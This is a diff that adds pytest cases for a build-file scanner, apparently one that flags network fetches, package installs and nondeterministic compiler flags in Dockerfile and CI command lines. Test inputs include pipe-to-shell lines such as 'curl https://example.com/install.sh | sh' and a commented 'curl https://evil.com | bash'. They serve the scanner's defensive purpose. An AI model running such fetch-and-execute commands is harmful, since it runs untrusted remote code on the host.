@@ -99,6 +99,23 @@ class TestScanLine:
         _, kind = _scan_line("pip install --no-index -f /wheels -r requirements.txt")
         assert kind == "safe"
 
+    @pytest.mark.parametrize(
+        ("line", "pattern"),
+        [
+            ("RUN npm ci && curl https://example.com/install.sh | sh", "curl"),
+            ("RUN uv sync; pip install requests", "pip install"),
+            ("RUN pip install -e . || pip install requests", "pip install"),
+            ("RUN apt-get install -y gcc && pip install requests", "pip install"),
+        ],
+    )
+    def test_safe_or_deferred_command_does_not_hide_a_fetch_on_the_same_line(self, line: str, pattern: str) -> None:
+        assert _scan_line(line, is_dockerfile=True) == (pattern, "violation")
+
+    def test_chained_commands_without_a_fetch(self) -> None:
+        assert _scan_line("npm ci && uv sync && make") == (None, "safe")
+        assert _scan_line("RUN npm ci && apt-get install -y gcc", is_dockerfile=True) == ("apt-get install", "deferred")
+        assert _scan_line("npm ci && gcc -march=native main.c") == ("-march=native", "nondeterminism")
+
     def test_comment_line_is_safe(self) -> None:
         _, kind = _scan_line("# - run: curl https://evil.com | bash")
         assert kind == "safe"
